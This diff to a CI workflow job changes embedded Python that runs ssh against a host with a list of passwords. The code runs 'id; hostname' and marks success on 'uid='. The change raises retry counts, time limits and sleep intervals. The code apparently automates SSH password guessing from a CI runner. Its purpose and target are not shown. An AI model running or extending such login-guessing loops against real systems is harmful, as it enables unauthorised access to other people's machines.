@@ -103,8 +103,8 @@ jobs:
                      user + '@' + HOST, 'id; hostname']
               rc = None; out = ''; dt = 0; presented = 0
               tb = time.time()
-              for k in range(40):
-                  if time.time() - tb > 120: break
+              for k in range(90):
+                  if time.time() - tb > 125: break
                   t0 = time.time()
                   try:
                       r = subprocess.run(cmd, env=env, stdin=subprocess.DEVNULL, capture_output=True, text=True, timeout=20 + 8*len(pws))
@@ -119,8 +119,8 @@ jobs:
                   low = out.lower()
                   if rc == 0 or ('permission denied' in low and presented >= len(pws)) or 'too many authentication' in low: break
                   # retry: dropped/busy connections are cheap (0.5s), timeouts costlier
-                  if 'timed out' in low and k >= 2: break
-                  time.sleep(0.7)
+                  if 'timed out' in low and k >= 6: break
+                  time.sleep(1.2)
               o = '|'.join(x.strip() for x in out.replace('\r','').split('\n') if x.strip())[:400]
               ok = (rc == 0 and 'uid=' in o)
               if ok: state = 'OK'
